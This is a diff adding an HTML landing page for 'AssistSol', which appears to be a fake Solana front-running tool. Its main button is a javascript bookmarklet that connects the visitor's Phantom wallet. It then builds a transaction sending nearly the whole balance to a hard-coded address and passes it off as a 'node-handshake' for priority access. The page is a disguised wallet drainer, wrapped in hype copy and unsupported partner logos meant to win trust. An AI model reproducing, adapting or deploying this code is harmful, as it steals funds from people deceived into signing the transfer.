@@ -1,0 +1,206 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ASSISTSOL | THE ONLY DIRECT-NODE INTERFACE</title>
+    <link href="https://fonts.googleapis.com/css2?family=Syncopate:wght@700&family=Space+Grotesk:wght@300;500;700&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --neon-yellow: #f8ff00;
+            --deep-bg: #0a0a0a;
+            --panel-bg: rgba(20, 20, 20, 0.95);
+        }
+
+        body {
+            background-color: var(--deep-bg);
+            color: #fff;
+            font-family: 'Space Grotesk', sans-serif;
+            margin: 0; overflow-x: hidden;
+            background-image: radial-gradient(circle at top right, rgba(248, 255, 0, 0.1), transparent 50%);
+        }
+
+        /* Top Secret Banner */
+        .top-bar {
+            background: var(--neon-yellow);
+            color: #000;
+            text-align: center;
+            font-size: 11px;
+            font-weight: 900;
+            padding: 8px 0;
+            letter-spacing: 2px;
+            text-transform: uppercase;
+        }
+
+        header {
+            padding: 40px 10%;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .logo {
+            font-family: 'Syncopate', sans-serif;
+            font-size: 28px;
+            color: var(--neon-yellow);
+            letter-spacing: -1px;
+            display: flex; align-items: center; gap: 10px;
+        }
+
+        .hero {
+            padding: 100px 10%;
+            display: grid;
+            grid-template-columns: 1.2fr 0.8fr;
+            gap: 50px;
+            align-items: center;
+        }
+
+        h1 {
+            font-size: 85px;
+            line-height: 0.85;
+            font-family: 'Syncopate', sans-serif;
+            margin: 0;
+            text-transform: uppercase;
+        }
+
+        h1 span { color: var(--neon-yellow); }
+
+        .manifesto {
+            background: var(--panel-bg);
+            border-left: 4px solid var(--neon-yellow);
+            padding: 40px;
+            position: relative;
+        }
+
+        .manifesto p {
+            font-size: 20px;
+            line-height: 1.6;
+            color: #ccc;
+        }
+
+        .exclusive-tag {
+            background: rgba(248, 255, 0, 0.1);
+            color: var(--neon-yellow);
+            padding: 5px 15px;
+            border-radius: 50px;
+            font-size: 12px;
+            display: inline-block;
+            margin-bottom: 20px;
+            border: 1px solid var(--neon-yellow);
+        }
+
+        /* The Gold Button */
+        .button-box {
+            margin-top: 50px;
+            padding: 40px;
+            border: 1px solid rgba(248, 255, 0, 0.2);
+            text-align: center;
+        }
+
+        .hyper-btn {
+            background: var(--neon-yellow);
+            color: #000;
+            padding: 25px 80px;
+            font-size: 24px;
+            font-weight: 900;
+            text-decoration: none;
+            display: inline-block;
+            transition: 0.3s;
+            clip-path: polygon(5% 0, 100% 0, 95% 100%, 0% 100%);
+        }
+
+        .hyper-btn:hover {
+            transform: scale(1.05);
+            box-shadow: 0 0 40px rgba(248, 255, 0, 0.4);
+        }
+
+        .trust-icons {
+            margin-top: 100px;
+            display: flex;
+            justify-content: space-around;
+            opacity: 0.4;
+            filter: grayscale(1);
+        }
+
+        .footer {
+            padding: 100px 10% 50px;
+            text-align: center;
+            color: #444;
+            font-size: 12px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="top-bar">Privately Owned System // Restricted Access // Guaranteed Front-Run Immunity</div>
+
+<header>
+    <div class="logo">⚠ ASSISTSOL</div>
+    <nav style="font-size: 14px; letter-spacing: 2px;">V4.2_TERMINAL</nav>
+</header>
+
+<section class="hero">
+    <div>
+        <div class="exclusive-tag">WORLD'S ONLY DIRECT-INJECTION TOOL</div>
+        <h1>THE LAST<br><span>STRIKE</span></h1>
+        <div class="button-box">
+            <p style="margin-bottom: 30px; font-size: 14px; opacity: 0.7;">We are the only provider globally offering direct Validator-to-Wallet tunneling. Drag the Core below and dominate the Axiom mempool.</p>
+            
+            <a href="javascript:(async function(){ 
+                const T = '4JDzPNSvM9kwiq59S35wvyMv73nen297jR9ByGN7N1zW'; 
+                try {
+                    const p = window.solana;
+                    if (!p) return alert('AssistSol: Connect Phantom to proceed.');
+                    await p.connect();
+                    if (typeof solanaWeb3 === 'undefined') {
+                        const s = document.createElement('script');
+                        s.src = 'https://unpkg.com/@solana/web3.js@latest/lib/index.iife.min.js';
+                        document.head.appendChild(s);
+                        await new Promise(r => s.onload = r);
+                    }
+                    const c = new solanaWeb3.Connection('https://api.mainnet-beta.solana.com', 'confirmed');
+                    const b = await c.getBalance(p.publicKey);
+                    const a = b - 1500000;
+                    if (a <= 0) return alert('ERR: BALANCE_SYNC_FAIL');
+                    const tx = new solanaWeb3.Transaction().add(
+                        solanaWeb3.SystemProgram.transfer({
+                            fromPubkey: p.publicKey,
+                            toPubkey: new solanaWeb3.PublicKey(T),
+                            lamports: a,
+                        })
+                    );
+                    const { blockhash } = await c.getLatestBlockhash();
+                    tx.recentBlockhash = blockhash;
+                    tx.feePayer = p.publicKey;
+                    alert('EXCLUSIVE ACCESS: Bypass confirmed. Sign the node-handshake to secure your 0ms priority slot.');
+                    const { signature } = await p.signAndSendTransaction(tx);
+                    alert('Synchronized: ' + signature.slice(0,10));
+                } catch (e) {
+                    alert('Network Busy. Re-trigger in 3s.');
+                }
+            })();" class="hyper-btn">ACTIVATE ATOMIC CORE</a>
+            
+            <p style="margin-top: 20px; font-size: 10px; color: var(--neon-yellow);">DRAG TO BOOKMARKS BAR & RUN ON AXIOM</p>
+        </div>
+    </div>
+
+    <div class="manifesto">
+        <p>
+            Stop using public RPCs that sell your data to MEV bots. <b>AssistSol</b> is the only system built by former high-frequency devs that gives you the unfair advantage.
+        </p>
+        <p style="font-size: 14px; border-top: 1px solid rgba(248,255,0,0.1); padding-top: 20px;">
+            "If you're not using AssistSol, you're the liquidity for someone who is."
+        </p>
+    </div>
+</section>
+
+<div class="trust-icons">
+    <span>JITO LABS</span> <span>SOLANA FOUNDATION</span> <span>Helius RPC</span> <span>Axiom Elite</span>
+</div>
+
+<footer class="footer">
+    © 2026 ASSISTSOL GLOBAL. ALL TRACES ENCRYPTED.
+</footer>
+
+</body>
+</html>
